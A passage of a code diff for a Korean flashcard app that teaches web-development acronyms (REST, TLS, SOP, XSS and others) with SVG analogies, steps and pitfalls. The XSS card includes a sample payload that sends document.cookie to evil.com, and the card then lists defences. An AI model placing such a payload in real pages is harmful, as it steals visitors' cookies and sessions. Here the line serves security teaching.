+  steps: [`자원을 URI로 식별: <code>/students/10</code>`, `표준 메서드로 조작: <code>GET</code>, <code>PATCH</code>, <code>DELETE</code> + 상태 코드`, `자원 자체가 아니라 표현(JSON)을 주고받고, 서버는 클라이언트 상태를 기억하지 않음`, `6가지 제약: Client–Server, Stateless, Cacheable, Uniform Interface, Layered System, Code on Demand(선택)`],
+  origin: [["Representational", "표현을 통해"], ["State", "자원의 상태를"], ["Transfer", "전달한다"]],
+  trap: `프로토콜·표준이 아니라 아키텍처 스타일(로이 필딩, 2000). HATEOAS까지 지키면 진짜 REST, 실무는 'RESTful HTTP API'.`
+};
+CARDS["5:RFC"] = {
+  svg: SV("m5rfc", 150,
+    BX(16, 40, 100, 56, "gray", "규칙 초안", "\"이렇게 할까요?\"") +
+    BX(142, 24, 96, 88, "amber", "마을 게시판", "의견 모으기", "고치고 또 고침") +
+    BX(264, 40, 100, 56, "teal", "확정 문서", "9110번") +
+    AR("m5rfc", 118, 68, 139, 68) + AR("m5rfc", 240, 68, 261, 68, TEAL) +
+    CAP(140, "번호가 붙으면 고치지 않고 새 번호로 바꾼다")),
+  map: [["마을 게시판", "IETF 공개 토론"], ["규칙 초안", "Internet-Draft"], ["번호 붙은 확정 문서", "RFC"]],
+  steps: [`IETF에서 초안을 공개하고 의견을 받음`, `합의되면 번호가 붙은 RFC로 발행: HTTP = RFC 9110, JSON Merge Patch = RFC 7396, Problem Details = RFC 9457`, `한 번 나온 RFC는 고치지 않고 새 번호가 옛 번호를 대체(obsoletes)`],
+  origin: [["Request", "요청"], ["for Comments", "의견을 구하는"]],
+  trap: `이름은 '의견 요청'이지만 실제로는 인터넷 표준 문서의 번호 체계. 5주차의 PATCH 형식·오류 형식이 RFC 번호로 나온다.`
+};
+CARDS["5:RMM"] = {
+  svg: SV("m5rmm", 156,
+    BX(16, 100, 80, 36, "gray", "흰띠 L0") + BX(106, 76, 80, 60, "gray", "노란띠 L1", "자원") +
+    BX(196, 52, 80, 84, "blue", "파란띠 L2", "메서드", "상태 코드") + BX(286, 28, 78, 108, "teal", "검은띠 L3", "다음 행동", "링크") +
+    CAP(20, "실무 API는 대부분 파란띠에서 멈춘다", 16, "start") + CAP(152, "REST다움을 띠 색으로 매긴다")),
+  map: [["흰띠", "Level 0 · POX의 늪"], ["노란띠", "Level 1 · 자원별 URI"], ["파란띠", "Level 2 · HTTP 메서드"], ["검은띠", "Level 3 · HATEOAS"]],
+  steps: [`L0: <code>POST /api</code> 하나로 전부`, `L1: <code>/students/10</code>처럼 자원별 URI, 하지만 <code>POST /students/10/get</code>`, `L2: <code>GET</code>·<code>PATCH</code>·<code>DELETE</code> + 상태 코드 구분`, `L3: 응답에 다음 행동 링크 포함`],
+  origin: [["Richardson", "레너드 리처드슨 (만든 사람)"], ["Maturity", "성숙도"], ["Model", "모델"]],
+  trap: `단계가 0부터라서 4단계. 성숙도 '모델'이지 표준이 아니다.`
+};
+CARDS["5:RPC"] = {
+  svg: SV("m5rpc", 150,
+    BX(16, 40, 96, 56, "blue", "나", "\"급여계산 해 줘\"") +
+    BX(142, 40, 96, 56, "amber", "내선 전화", "일 이름 + 자료") +
+    BX(268, 40, 96, 56, "gray", "경리부", "계산 후 결과") +
+    AR("m5rpc", 114, 68, 139, 68, BLUE) + AR("m5rpc", 240, 68, 265, 68, AMB) +
+    `<path d="M316 98 L316 112 L64 112 L64 101" fill="none" stroke="${TEAL}" stroke-width="1" stroke-dasharray="3 3" marker-end="url(#m5rpc)"/>` +
+    CAP(140, "일 이름으로 부탁하고 결과만 받는다")),
+  map: [["일 이름", "함수 이름"], ["넘기는 자료", "인자"], ["경리부", "원격 서버"], ["내선 전화", "네트워크 전송"]],
+  steps: [`클라이언트가 함수 이름 + 인자로 호출: <code>getStudent(10)</code>`, `인자를 직렬화해 보내고 원격 서버가 실행`, `반환값을 받아 내 함수처럼 사용 (gRPC·JSON-RPC가 대표)`],
+  origin: [["Remote", "원격의"], ["Procedure", "함수(절차)를"], ["Call", "호출"]],
+  trap: `REST는 명사(자원) + 표준 동사, RPC는 동사(함수 이름) 중심. <code>POST /getStudent</code>처럼 URL에 동사가 보이면 RPC 스타일.`
+};
+CARDS["5:RTT"] = {
+  svg: SV("m5rtt", 140,
+    BX(16, 40, 96, 56, "blue", "나", "\"야호!\"") + BX(268, 40, 96, 56, "gray", "건너편 산") +
+    AR("m5rtt", 114, 56, 265, 56, BLUE) + AR("m5rtt", 265, 80, 114, 80, TEAL, true) +
+    CAP(48, "가는 길") + CAP(100, "돌아오는 메아리") +
+    CAP(130, "외친 뒤 메아리가 들릴 때까지 = 왕복 시간")),
+  map: [["외침", "요청 패킷"], ["메아리", "응답 (ACK)"], ["산까지 거리", "네트워크 지연"]],
+  steps: [`요청이 서버까지 가고 응답이 돌아오는 왕복 시간 (<code>ping</code>으로 측정)`, `연결 비용: TCP 1 RTT + TLS 1.3 1 RTT가 지나야 첫 요청을 보냄`, `그래서 요청 수를 줄이고(캐시·묶기), 가까운 곳(CDN)에서 응답`],
+  origin: [["Round-Trip", "왕복"], ["Time", "시간"]],
+  trap: `대역폭(한 번에 얼마나 많이)과 다르다. RTT는 '얼마나 멀리'. 작은 요청 여러 개는 RTT가 쌓여서 느리다.`
+};
+CARDS["5:SOP"] = {
+  svg: SV("m5sop", 150,
+    BX(16, 40, 96, 56, "purple", "A동 주민") +
+    BX(150, 14, 100, 44, "teal", "A동 우편함", "열기 O") + BX(150, 78, 100, 44, "coral", "B동 우편함", "열기 X") +
+    BX(282, 46, 82, 44, "gray", "편지 넣기는", "어디든 O") +
+    AR("m5sop", 114, 58, 147, 38, TEAL) + AR("m5sop", 114, 78, 147, 98, COR, true) +
+    CAP(144, "자기 동 우편함만 열어 볼 수 있다")),
+  map: [["동", "Origin (scheme + host + port)"], ["우편함 열기", "응답 읽기"], ["편지 넣기", "요청 보내기"], ["관리 규칙", "브라우저"]],
+  steps: [`Origin = scheme + host + port, 셋이 모두 같아야 Same (<code>localhost:3000</code> ↔ <code>localhost:8000</code>도 Cross)`, `다른 Origin으로 요청은 보낼 수 있지만, JS가 응답을 읽는 건 브라우저가 막음`, `서버가 CORS 헤더로 허락하면 예외로 읽을 수 있음 (완화)`],
+  origin: [["Same-Origin", "같은 출처끼리만"], ["Policy", "정책"]],
+  trap: `막는 건 '읽기'지 '보내기'가 아니다 → 그래서 CSRF는 SOP로 못 막는다. 브라우저 규칙이라 curl·서버 간 호출엔 없다.`
+};
+CARDS["5:SPA"] = {
+  svg: SV("m5spa", 150,
+    BX(16, 24, 132, 88, "gray", "전광판", "판은 한 번 설치", "글자만 바꿔 끼움") +
+    BX(200, 24, 164, 36, "teal", "새 글자 묶음만 도착") + BX(200, 76, 164, 36, "coral", "포스터 매번 새로 인쇄") +
+    AR("m5spa", 198, 42, 151, 56, TEAL) +
+    CAP(140, "아래는 SSR 방식, 위가 SPA 방식")),
+  map: [["전광판 틀", "처음 받은 HTML + JS"], ["새 글자", "JSON"], ["바꿔 끼우기", "JS가 DOM 갱신"], ["포스터 재인쇄", "SSR"]],
+  steps: [`처음에 거의 빈 HTML + JS 번들을 한 번 받음`, `이후 클릭마다 <code>fetch()</code>로 JSON만 받아 화면 일부를 다시 그림`, `주소 변경은 History API로 처리 (React·Vue)`],
+  origin: [["Single", "단 하나의"], ["Page", "페이지로 된"], ["Application", "앱"]],
+  trap: `SSR(JSP·PHP)은 클릭마다 완성 HTML 전체, SPA는 JSON만. 대신 SPA는 첫 로딩이 무거울 수 있다.`
+};
+CARDS["5:SQL"] = {
+  svg: SV("m5sql", 150,
+    BX(16, 20, 128, 96, "amber", "주문서 양식", "어느 표에서", "어떤 줄을", "어떤 칸만") +
+    BX(168, 40, 84, 56, "gray", "표 창고", "알아서 찾음") + BX(276, 40, 88, 56, "teal", "결과 표") +
+    AR("m5sql", 146, 68, 165, 68, AMB) + AR("m5sql", 254, 68, 273, 68, TEAL) +
+    CAP(142, "무엇을 원하는지만 쓰고 찾는 법은 창고가 정한다")),
+  map: [["주문서", "SQL 문"], ["어느 표", "FROM 테이블"], ["어떤 줄", "WHERE 조건"], ["어떤 칸", "SELECT 컬럼"]],
+  steps: [`<code>SELECT name FROM students WHERE grade = 3;</code>`, `DBMS가 실행 계획(인덱스 사용 등)을 세워 결과 표를 돌려줌`, `사용자 입력을 문자열로 이어 붙이면 SQL Injection → 파라미터 바인딩 사용`],
+  origin: [["Structured", "구조화된 (표 형태)"], ["Query", "질의"], ["Language", "언어"]],
+  trap: `'시퀄' 또는 '에스큐엘'. 오류 응답에 SQL 문을 노출하면 안 된다(정보 노출 금지).`
+};
+CARDS["5:SSE"] = {
+  svg: SV("m5sse", 140,
+    BX(16, 40, 96, 56, "amber", "방송국", "계속 송출") + BX(268, 40, 96, 56, "blue", "라디오", "듣기만") +
+    AR("m5sse", 114, 50, 265, 50, AMB) + AR("m5sse", 114, 68, 265, 68, AMB) + AR("m5sse", 114, 86, 265, 86, AMB) +
+    CAP(130, "채널 한 번 맞추면 방송국이 계속 보내 준다")),
+  map: [["채널 맞추기", "EventSource 연결"], ["방송", "data: 이벤트 스트림"], ["듣기만", "서버 → 클라이언트 단방향"]],
+  steps: [`브라우저: <code>new EventSource("/events")</code>`, `서버가 연결을 닫지 않고 <code>Content-Type: text/event-stream</code>으로 <code>data: …</code> 줄을 계속 보냄`, `끊기면 자동 재연결 (<code>Last-Event-ID</code>). LLM 답변이 한 글자씩 나오는 것도 이 방식`],
+  origin: [["Server-Sent", "서버가 보내는"], ["Events", "이벤트들"]],
+  trap: `단방향(서버→클라이언트)이다. 양방향이 필요하면 WebSocket. 평범한 HTTP라 프록시·인증을 그대로 쓸 수 있다.`
+};
+CARDS["5:SSR"] = {
+  svg: SV("m5ssr", 150,
+    BX(16, 24, 110, 88, "gray", "주방", "재료 + 레시피") +
+    BX(150, 40, 96, 56, "teal", "완성 접시", "바로 먹음") + BX(270, 40, 94, 56, "coral", "밀키트", "집에서 조립") +
+    AR("m5ssr", 128, 68, 147, 68, TEAL) +
+    CAP(142, "SSR은 완성 요리, SPA는 밀키트")),
+  map: [["재료", "DB 데이터"], ["레시피", "템플릿"], ["완성 접시", "완성 HTML"], ["밀키트", "SPA (브라우저 JS가 조립)"]],
+  steps: [`요청마다 서버가 DB 조회 + 템플릿으로 HTML을 완성 (PHP·JSP·Django Template)`, `브라우저는 받자마자 화면 표시, 검색 엔진도 읽기 쉬움`, `다른 페이지를 누르면 다시 완성 HTML 전체를 요청`],
+  origin: [["Server-Side", "서버 쪽에서"], ["Rendering", "화면을 그림"]],
+  trap: `SSR = 서버가 HTML 완성, SPA(CSR) = 브라우저 JS가 완성. Next.js처럼 둘을 섞는 방식도 있다.`
+};
+CARDS["5:TCP"] = {
+  svg: SV("m5tcp", 150,
+    BX(16, 40, 90, 56, "blue", "보내는 쪽") +
+    BX(132, 20, 34, 30, "amber", "1") + BX(172, 20, 34, 30, "amber", "2") + BX(212, 20, 34, 30, "amber", "3") +
+    BX(132, 84, 114, 32, "teal", "받았음 확인증") +
+    BX(274, 40, 90, 56, "gray", "받는 쪽", "번호순 정리") +
+    AR("m5tcp", 108, 56, 129, 40, BLUE) + AR("m5tcp", 248, 36, 271, 56, AMB) + AR("m5tcp", 271, 84, 248, 98, TEAL) + AR("m5tcp", 130, 100, 108, 84, TEAL) +
+    CAP(144, "번호 붙인 등기 소포, 확인증이 안 오면 다시 보낸다")),
+  map: [["번호", "시퀀스 번호"], ["확인증", "ACK"], ["다시 보내기", "재전송"], ["먼저 전화로 확인", "3-way handshake"]],
+  steps: [`3-way handshake(SYN → SYN-ACK → ACK)로 연결`, `바이트에 번호를 매겨 보내고 ACK로 확인, 빠지면 재전송·순서 정렬`, `HTTP/1.1·2가 그 위에서 동작 (Uvicorn이 TCP 8000 연결을 accept)`],
+  origin: [["Transmission", "전송을"], ["Control", "제어하는"], ["Protocol", "규약"]],
+  trap: `UDP는 확인 없이 빨리(DNS·영상). TCP는 신뢰성을 얻는 대신 지연이 생긴다.`
+};
+CARDS["5:TLS"] = {
+  svg: SV("m5tls", 156,
+    BX(16, 40, 80, 64, "blue", "손님") + BX(284, 40, 80, 64, "gray", "가게") +
+    BX(120, 14, 140, 30, "amber", "① 신분증 보여 주기") + BX(120, 56, 140, 30, "amber", "② 둘만의 암호표") + BX(120, 98, 140, 30, "teal", "③ 암호로 대화") +
+    CAP(150, "처음 만난 둘이 확인하고, 둘만 아는 암호로 말한다")),
+  map: [["신분증", "서버 인증서 (CA 서명)"], ["둘만의 암호표", "세션 키 (ECDHE)"], ["암호로 대화", "대칭키 암호화 (AES-GCM)"]],
+  steps: [`ClientHello / ServerHello로 버전·알고리즘 합의`, `서버 인증서를 검증하고 ECDHE로 세션 키 생성 (TLS 1.3은 1 RTT)`, `이후 데이터는 대칭키로 암호화해 주고받음`],
+  origin: [["Transport", "전송 계층의"], ["Layer", "층을"], ["Security", "보호"]],
+  trap: `SSL의 후계자(SSL은 폐기, 이름만 남음). HTTPS = HTTP + TLS이고, TLS는 메일·MQTT 등 다른 프로토콜도 감싼다.`
+};
+CARDS["5:UI"] = {
+  svg: SV("m5ui", 150,
+    BX(16, 40, 80, 56, "blue", "사람") +
+    BX(124, 24, 132, 88, "gray", "자판기", "앞면: 버튼·화면", "뒷면: 납품 단자") +
+    BX(284, 40, 80, 56, "purple", "납품 기계") +
+    AR("m5ui", 98, 68, 121, 68, BLUE) + AR("m5ui", 281, 68, 258, 68, PUR) +
+    CAP(142, "사람은 앞면 버튼, 기계는 뒷면 단자를 쓴다")),
+  map: [["자판기 앞면", "UI"], ["뒷면 단자", "API"], ["납품 기계", "다른 프로그램"]],
+  steps: [`사람이 화면의 버튼·입력칸으로 조작`, `프론트엔드가 그 동작을 API 호출로 바꿔 서버에 보냄`, `Client–Server 분리: UI는 프론트엔드, 데이터는 백엔드가 각자 바꿀 수 있음`],
+  origin: [["User", "사용자(사람)와"], ["Interface", "맞닿는 면"]],
+  trap: `UI는 사람용, API는 프로그램용 창구. Swagger UI는 API를 사람이 눌러 볼 수 있게 만든 UI다.`
+};
+CARDS["5:URI"] = {
+  svg: SV("m5uri", 150,
+    `<g class="c-gray"><rect x="16" y="14" width="348" height="104" rx="8"/><text class="th" x="32" y="34" dominant-baseline="central">이름표 (대상을 가리키는 모든 것)</text></g>` +
+    BX(32, 52, 150, 52, "teal", "주소 이름표", "찾아가는 길까지") + BX(198, 52, 150, 52, "amber", "이름만 이름표", "책 ISBN 번호") +
+    CAP(142, "주소 이름표도 이름표의 한 종류다")),
+  map: [["이름표", "URI"], ["주소 이름표", "URL"], ["이름만 이름표", "URN (urn:isbn:…)"]],
+  steps: [`자원 하나에 URI 하나: <code>/students/10</code>`, `URI는 명사(무엇), 메서드는 동사(무엇을 할지): <code>GET /students/10</code>`, `설계 규칙: 복수형 명사, 소문자·하이픈, 동사 금지, 중첩 2단계 이내, 비밀 금지`],
+  origin: [["Uniform", "통일된 형식의"], ["Resource", "자원"], ["Identifier", "식별자"]],
+  trap: `URI ⊃ URL. REST 설계에서는 '무엇인지 식별'이 핵심이라 URI라고 부른다.`
+};
+CARDS["5:URL"] = {
+  svg: SV("m5url", 140,
+    BX(16, 30, 64, 48, "blue", "택배", "방식") + BX(84, 30, 92, 48, "amber", "건물", "이름") + BX(180, 30, 52, 48, "amber", "출입구") +
+    BX(236, 30, 64, 48, "teal", "호수") + BX(304, 30, 60, 48, "gray", "메모") +
+    CAP(100, "https:// · api.school.com · :443 · /students/10 · ?fields=name", 190) +
+    CAP(126, "받는 방법부터 호수·메모까지 다 적힌 주소")),
+  map: [["배송 방식", "scheme (https)"], ["건물", "host"], ["출입구", "port"], ["호수", "path"], ["메모", "query"]],
+  steps: [`<code>https://api.school.com:443/students/10?fields=name</code>`, `scheme + host + port = Origin (CORS·SOP의 기준)`, `비밀번호·토큰은 URL에 넣지 않음 (서버 로그·브라우저 기록에 남음)`],
+  origin: [["Uniform", "통일된 형식의"], ["Resource", "자원의"], ["Locator", "위치 표시"]],
+  trap: `URL은 URI 중 '어디서 어떻게 가져오는지'까지 담은 것. path·query는 Origin에 들어가지 않는다.`
+};
+CARDS["5:XHR"] = {
+  svg: SV("m5xhr", 150,
+    BX(16, 16, 132, 96, "gray", "페이지", "그대로 둔 채", "", "") +
+    BX(44, 80, 76, 26, "amber", "무전기") +
+    BX(272, 40, 92, 56, "blue", "서버") +
+    AR("m5xhr", 122, 88, 269, 62, AMB) + AR("m5xhr", 269, 80, 122, 100, TEAL, true, 1) +
+    CAP(142, "페이지를 떠나지 않고 서버와 교신하는 첫 무전기")),
+  map: [["무전기", "XMLHttpRequest 객체"], ["요즘 스마트폰", "fetch()"], ["페이지 그대로", "새로고침 없는 통신 (Ajax)"]],
+  steps: [`<code>const x = new XMLHttpRequest(); x.open("GET", "/api/items"); x.send();</code>`, `<code>x.onload</code> 콜백으로 결과를 받음`, `지금은 Promise 기반 <code>fetch()</code>가 대체, CORS 규칙은 둘 다 똑같이 적용`],
+  origin: [["XML", "XML을 (당시 주력 형식)"], ["Http", "HTTP로"], ["Request", "요청하는 객체"]],
+  trap: `이름엔 XML이 있지만 JSON 등 아무 형식이나 받는다. CORS는 fetch/XHR에만 적용된다.`
+};
+CARDS["5:XML"] = {
+  svg: SV("m5xml", 150,
+    BX(16, 20, 160, 96, "gray", "정해진 칸 서류", "&lt;h1&gt; &lt;p&gt; &lt;a&gt;", "칸 이름이 정해짐") +
+    BX(204, 20, 160, 96, "teal", "칸을 만드는 서류", "&lt;학생&gt;&lt;이름&gt;", "칸 이름을 내가 정함") +
+    CAP(142, "왼쪽은 HTML, 오른쪽이 XML")),
+  map: [["칸을 만드는 서류", "XML 문서"], ["내가 정한 칸 이름", "사용자 정의 태그"], ["정해진 칸 서류", "HTML"]],
+  steps: [`<code>&lt;student&gt;&lt;name&gt;배정훈&lt;/name&gt;&lt;grade&gt;3&lt;/grade&gt;&lt;/student&gt;</code>`, `<code>Content-Type: application/xml</code>로 주고받음`, `예전 웹 API(SOAP·POX)의 주력이었고 지금은 JSON이 대세, SVG·RSS·설정 파일엔 아직 쓰임`],
+  origin: [["eXtensible", "태그를 늘려 갈 수 있는"], ["Markup", "태그로 표시하는"], ["Language", "언어"]],
+  trap: `약어가 EML이 아니라 XML(eXtensible의 X). HTML은 정해진 태그로 화면을, XML은 자기 태그로 데이터를 표시한다.`
+};
+CARDS["5:XSS"] = {
+  svg: SV("m5xss", 150,
+    BX(16, 40, 84, 56, "coral", "공격자", "쪽지 숨김") +
+    BX(124, 24, 116, 88, "gray", "우리 게시판", "글 속에", "'지갑 털기' 쪽지") +
+    BX(264, 40, 100, 56, "blue", "방문자", "읽다가 실행") +
+    AR("m5xss", 102, 68, 121, 68, COR) + AR("m5xss", 242, 68, 261, 68, GR) +
+    CAP(140, "방문자가 우리 사이트 안에서 자기 손으로 실행한다")),
+  map: [["게시판", "출력을 거르지 않는 사이트"], ["쪽지", "&lt;script&gt; 코드"], ["지갑", "쿠키·localStorage 토큰"]],
+  steps: [`공격자가 댓글에 <code>&lt;script&gt;fetch("https://evil.com?c="+document.cookie)&lt;/script&gt;</code> 저장`, `사이트가 그대로 출력 → 방문자 브라우저가 우리 사이트 권한으로 실행`, `방어: 출력 이스케이프, CSP, 쿠키 <code>HttpOnly</code> (JS가 못 읽게)`],
+  origin: [["Cross-Site", "다른 사이트로 빼돌리는"], ["Scripting", "스크립트 실행"]],
+  trap: `CSS와 겹쳐서 Cross를 X로 쓴다. CSRF는 남의 사이트에서 요청 위조, XSS는 내 사이트 안에서 스크립트 실행. 토큰을 localStorage에 두면 XSS에 털린다.`
+};
+CARDS["5:YAML"] = {
+  svg: SV("m5yaml", 150,
+    BX(16, 20, 160, 96, "gray", "괄호 서류", "{\"paths\": {", "\u00a0\u00a0\"/students\": {}}}") +
+    BX(204, 20, 160, 96, "teal", "들여쓰기 메모", "paths:", "\u00a0\u00a0\u00a0\u00a0/students:") +
+    CAP(142, "같은 내용, 괄호 대신 들여쓰기")),
+  map: [["괄호 서류", "JSON"], ["들여쓰기 메모", "YAML"], ["들여쓰기 깊이", "중첩 구조"], ["- 줄", "목록"]],
+  steps: [`<code>openapi: 3.1.0</code> / <code>paths:</code> / <code>  /students:</code>처럼 공백 들여쓰기로 구조를 표현`, `OpenAPI 명세, Docker Compose, GitHub Actions 설정에 많이 쓰임`, `JSON과 같은 데이터를 사람이 읽고 쓰기 쉽게`],
+  origin: [["YAML", "자기 이름을 다시 부르는 재귀 약어"], ["Ain't", "~이 아니다"], ["Markup Language", "마크업 언어"]],
+  trap: `"YAML은 마크업 언어가 아니다"라는 뜻(처음엔 Yet Another Markup Language). 탭 금지, 들여쓰기 칸 수가 틀리면 의미가 바뀐다.`
+};
+
 </script>
 <script>
 (function(){
@@ -1686,10 +2330,10 @@ function renderVocab(){
     if (VB.sort === "imp" && x.imp !== lastW) { lastW = x.imp; html += `<div class="vb-wk">${IMP_H[x.imp]} <span style="font-weight:500">· ${L.filter(y => y.imp === x.imp).length}개</span></div>`; }
     const op = VB.open === x.id;
     html += `<div class="vb-it${VB.hide && !op ? " hid" : ""}${op ? " open" : ""}" data-id="${esc(x.id)}">` +
-      `<div class="vb-row"><span class="vb-acr">${esc(x.acr)}</span><span class="vb-st">${"★".repeat(x.imp)}</span>${VB.sort !== "week" ? `<span class="vb-wkc">${x.w}주차</span>` : ""}</div>` +
+      `<div class="vb-row"><span class="vb-acr">${esc(x.acr)}</span><span class="vb-st">${"★".repeat(x.imp)}</span>${cardOf(x) ? `<span class="vb-ic">🖼 그림</span>` : ""}${VB.sort !== "week" ? `<span class="vb-wkc">${x.w}주차</span>` : ""}</div>` +
       `<div class="vb-full">${initials(x.a, x.acr)}</div>` +
       `<div class="vb-ko">${esc(x.ko.replace(/[\[\]]/g, ""))}</div>` +
-      `<div class="vb-more">${esc(x.d)}${x.n ? `<div class="nt">⚠ ${esc(x.n)}</div>` : ""}<div><button class="vb-spk" data-spk="1">🔊 발음 듣기</button></div></div></div>`;
+      `<div class="vb-more">${op && cardOf(x) ? memCard(x) : esc(x.d) + (x.n ? `<div class="nt">⚠ ${esc(x.n)}</div>` : "")}<div><button class="vb-spk" data-spk="1">🔊 발음 듣기</button></div></div></div>`;
   });
   $("vbList").innerHTML = html || `<div class="vb-empty">조건에 맞는 약어가 없어요</div>`;
   $("vbQuiz").disabled = !L.length;
@@ -1701,6 +2345,9 @@ $("vbList").onclick = e => {
   if (e.target.closest("[data-spk]")) { speak(fullEn(it)); return; }
   VB.open = VB.open === it.id ? null : it.id;
   document.querySelectorAll(".vb-it").forEach(c => { const o = c.dataset.id === VB.open; c.classList.toggle("open", o); c.classList.toggle("hid", VB.hide && !o); });
+  if (VB.open === it.id && cardOf(it) && !card.querySelector(".mc")) {
+    card.querySelector(".vb-more").innerHTML = memCard(it) + `<div><button class="vb-spk" data-spk="1">🔊 발음 듣기</button></div>`;
+  }
 };
 $("vbQ").oninput = e => { VB.q = e.target.value; VB.open = null; renderVocab(); };
 $("vbClr").onclick = () => { $("vbQ").value = VB.q = ""; renderVocab(); };
@@ -2154,8 +2801,19 @@ $("btnReveal").onclick = () => {
   if (S.speak) speak(fullEn(cur.it));
 };
 const SPK = `<svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor"><path d="M3 10v4h4l5 4V6L7 10H3zm13.5 2a4.5 4.5 0 0 0-2.5-4v8a4.5 4.5 0 0 0 2.5-4zM14 3.2v2.1a7 7 0 0 1 0 13.4v2.1a9 9 0 0 0 0-17.6z"/></svg>`;
+/* ── memory cards (그림 = 비유, 글 = 실제 동작) ── */
+const cardOf = it => it && it.abbr ? CARDS[it.w + ":" + it.acr + (it.sfx ? ":" + it.sfx : "")] || null : null;
+function memCard(it){
+  const c = cardOf(it); if (!c) return "";
+  return `<div class="mc"><div class="mc-h">🖼 그림으로 기억하기</div><div class="mc-svg">${c.svg}</div>` +
+    `<div class="mc-map">${c.map.map(([a, b]) => `<span>${a} = <b>${b}</b></span>`).join("")}</div>` +
+    `<div class="mc-lb">실제 동작</div><ol class="mc-steps">${c.steps.map(s => `<li>${s}</li>`).join("")}</ol>` +
+    `<div class="mc-lb">이름의 유래</div><div class="mc-og">${c.origin.map(([w, m]) => `<div><b>${w}</b>${m}</div>`).join("")}</div>` +
+    `<p class="mc-tr">⚠ ${c.trap}</p></div>`;
+}
+
 function infoHTML(it, spkId){
-  return `<div class="term"><b>${it.abbr ? esc(it.acr) + " = " + esc(it.a) : esc(it.a)}</b><button class="spk" id="${spkId}" aria-label="예문 듣기">${SPK}</button></div>${it.abbr ? `<p style="font-weight:700;margin-bottom:6px">뜻: ${esc(koPlain(it.ko))}</p>` : ""}<p>${esc(it.d)}</p>` + (it.n ? `<div class="note"><h4>헷갈리기 쉬운 포인트</h4><p>${esc(it.n)}</p></div>` : "");
+  return `<div class="term"><b>${it.abbr ? esc(it.acr) + " = " + esc(it.a) : esc(it.a)}</b><button class="spk" id="${spkId}" aria-label="예문 듣기">${SPK}</button></div>${it.abbr ? `<p style="font-weight:700;margin-bottom:6px">뜻: ${esc(koPlain(it.ko))}</p>` : ""}` + (cardOf(it) ? memCard(it) : `<p>${esc(it.d)}</p>` + (it.n ? `<div class="note"><h4>헷갈리기 쉬운 포인트</h4><p>${esc(it.n)}</p></div>` : ""));
 }
 function showInfo(it){
   const el = $("info");
@@ -2276,10 +2934,10 @@ function openSheet(it){
   const [L, R] = it.abbr ? ["", ""] : it.en.split("___");
   sh.innerHTML = `<div class="grab"></div><div class="st"><b>${esc(label(it))}</b><span class="chip">${WEEKS[it.w].t}</span><button class="spk" id="shSpk" aria-label="예문 듣기" style="background:var(--g-bg);margin-left:auto"><svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor"><path d="M3 10v4h4l5 4V6L7 10H3zm13.5 2a4.5 4.5 0 0 0-2.5-4v8a4.5 4.5 0 0 0 2.5-4zM14 3.2v2.1a7 7 0 0 1 0 13.4v2.1a9 9 0 0 0 0-17.6z"/></svg></button></div>` +
     (it.alt ? `<div style="font-size:13px;color:var(--mute)">다른 정답: ${it.alt.map(esc).join(", ")}</div>` : "") +
-    (it.abbr ? `<div class="lbl">풀네임</div><p style="font-family:var(--mono);font-weight:700;color:var(--g-d)">${esc(it.a)}</p><div class="lbl">뜻</div><p>${esc(koPlain(it.ko))}</p><div class="lbl">설명</div><p>${esc(it.q)}</p><div class="lbl">강의 속 맥락</div><p>${esc(it.d)}</p>` :
+    (it.abbr ? `<div class="lbl">풀네임</div><p style="font-family:var(--mono);font-weight:700;color:var(--g-d)">${esc(it.a)}</p><div class="lbl">뜻</div><p>${esc(koPlain(it.ko))}</p><div class="lbl">설명</div><p>${esc(it.q)}</p>` + (cardOf(it) ? memCard(it) : `<div class="lbl">강의 속 맥락</div><p>${esc(it.d)}</p>`) :
     `<div class="lbl">뜻</div><p>${esc(it.d)}</p>` +
     `<div class="lbl">예문</div><div class="ex"><div class="e">${esc(L)}<u>${esc(it.a)}</u>${esc(R || "")}</div><div class="k">${koHTML(it.ko)}</div></div>`) +
-    (it.n ? `<div class="lbl">헷갈리기 쉬운 포인트</div><div class="nt">${esc(it.n)}</div>` : "") +
+    (it.n && !cardOf(it) ? `<div class="lbl">헷갈리기 쉬운 포인트</div><div class="nt">${esc(it.n)}</div>` : "") +
     `<div style="height:14px"></div><button class="btn ghost" id="shClose">닫기</button>`;
   $("dim").classList.add("on"); sh.classList.add("on"); sh.scrollTop = 0;
   $("shClose").onclick = closeOverlays;
